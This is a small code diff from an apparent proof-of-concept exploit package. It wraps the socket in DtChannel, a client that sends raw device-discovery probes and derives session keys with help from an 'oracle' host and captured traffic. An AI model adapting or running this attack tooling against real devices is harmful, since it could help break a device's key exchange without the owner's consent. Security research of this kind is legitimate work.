@@ -17,7 +17,7 @@ from poc.dt_layout import payload_directory, metadata_file, entry_manifest
 from poc.dt_ppr_client import derive_with_oracle
 from poc.dt_ppr_power import CAPTURED_BODY
 from poc.dt_save_choice import SMALL_REST, pair_key
-from poc.dt_psk_client import command_header, derive_keys, recv_exact, recv_record, send_record
+from poc.dt_psk_client import command_header, derive_keys, hold_connection, recv_exact, recv_record, send_record
 
 SRCH = b"SRCH * HTTP/1.1\ndevice-discovery-protocol-version:00030000\n"
 LAUNCH4 = b"LAUNCH4 * HTTP/1.1\ndevice-discovery-protocol-version:00030000\n"
@@ -63,7 +63,7 @@ def discovery_versions(response):
 
 class DtChannel:
     def __init__(self, host, port, oracle_host, oracle_port, local_psk=False, version=0x130):
-        self.sock = socket.create_connection((host, port), timeout=10)
+        self.sock = hold_connection(socket.create_connection((host, port), timeout=10))
         self.sock.settimeout(310)
         client_value = os.urandom(16)
         self.sock.sendall(client_value + bytes(48))
